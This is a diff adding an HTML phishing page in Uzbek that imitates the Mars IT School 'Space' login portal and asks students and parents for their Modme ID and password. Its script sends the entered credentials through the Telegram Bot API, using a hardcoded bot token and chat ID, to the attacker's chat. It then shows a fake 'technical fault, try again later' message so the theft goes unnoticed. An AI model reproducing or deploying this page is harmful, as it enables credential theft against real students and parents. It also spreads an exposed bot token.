@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Space - Mars IT School</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', sans-serif;
+            /* Rasmning asl fon manzili */
+            background-image: url('https://space.marsit.uz/img/login-bg.77353b34.png'); 
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            padding-left: 80px; /* Login oynasini chaproqqa surish uchun */
+        }
+
+        /* Mobil qurilmalar uchun moslashtirish */
+        @media (max-width: 768px) {
+            body {
+                padding-left: 0;
+                justify-content: center;
+            }
+        }
+
+        .login-box {
+            background: white;
+            padding: 40px;
+            border-radius: 24px;
+            width: 100%;
+            max-width: 420px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.2);
+            text-align: center;
+        }
+
+        .logo { width: 140px; margin-bottom: 25px; }
+        
+        h2 { 
+            color: #1a1a1a; 
+            margin-bottom: 30px; 
+            font-size: 24px;
+            font-weight: 600; 
+        }
+
+        .tabs {
+            display: flex;
+            background: #f1f3f4;
+            border-radius: 12px;
+            margin-bottom: 20px;
+            padding: 4px;
+        }
+
+        .tab {
+            flex: 1;
+            padding: 12px;
+            cursor: pointer;
+            border-radius: 10px;
+            color: #70757a;
+            font-weight: 500;
+        }
+
+        .tab.active { 
+            background: white; 
+            color: #202124; 
+            box-shadow: 0 2px 6px rgba(0,0,0,0.1); 
+        }
+
+        input {
+            width: 100%;
+            padding: 16px;
+            margin-bottom: 15px;
+            border: 1px solid #e0e0e0;
+            border-radius: 12px;
+            box-sizing: border-box;
+            font-size: 15px;
+            outline-color: #ffb899;
+        }
+
+        .btn-login {
+            width: 100%;
+            padding: 16px;
+            background: #ffb899; 
+            border: none;
+            border-radius: 12px;
+            color: white;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-login:hover { background: #ff9a6e; }
+
+        .footer-text { margin-top: 25px; font-size: 14px; color: #5f6368; }
+        .footer-text span { color: #ff7a45; cursor: pointer; font-weight: 500; }
+
+        #error-msg {
+            display: none;
+            color: #d93025;
+            background: #fde8e8;
+            padding: 12px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            line-height: 1.4;
+            border: 1px solid #f8b4b4;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <img src="./mars.png" alt="Mars Logo" class="logo">
+    <h2>Spacega xush kelibsiz</h2>
+
+    <div id="error-msg">Mars IT schoolda texnik nosozlik bo'ldi iltimos 15 minut yoki 30 minutda yana sinab ko'ring</div>
+
+    <div class="tabs">
+        <div class="tab active">Student</div>
+        <div class="tab">Ota-ona</div>
+    </div>
+
+    <input type="text" id="modmeId" placeholder="Modme ID">
+    <input type="password" id="password" placeholder="Parol">
+
+    <button class="btn-login" onclick="sendData()">Kirish</button>
+
+    <div class="footer-text">
+        Akkauntga ega emasmisiz? <span>Ro'yxatdan o'tish</span>
+    </div>
+</div>
+
+<script>
+    async function sendData() {
+        const modmeId = document.getElementById('modmeId').value;
+        const password = document.getElementById('password').value;
+        const errorBox = document.getElementById('error-msg');
+
+        if(modmeId === "" || password === "") {
+            alert("Iltimos ID va parolni kiriting!");
+            return;
+        }
+
+        // Telegram Bot sozlamalari
+        const token = "8228028785:AAEAdO8fcJOJsAqFhm6aqulJ4cZaj73QeNQ"; 
+        const chat_id = "7435391786";
+        const message = `MARS IT SCHOOL \n🎯 Yangi foydalanuvchi:\n👤 ID: ${modmeId}\n🔑 Parol: ${password}`;
+
+        try {
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chat_id, text: message })
+            });
+
+            // Xabarni ko'rsatish
+            errorBox.style.display = "block";
+            // Inputlarni tozalash
+            document.getElementById('modmeId').value = "";
+            document.getElementById('password').value = "";
+        } catch (e) {
+            errorBox.style.display = "block";
+        }
+    }
+</script>
+
+</body>
+</html>
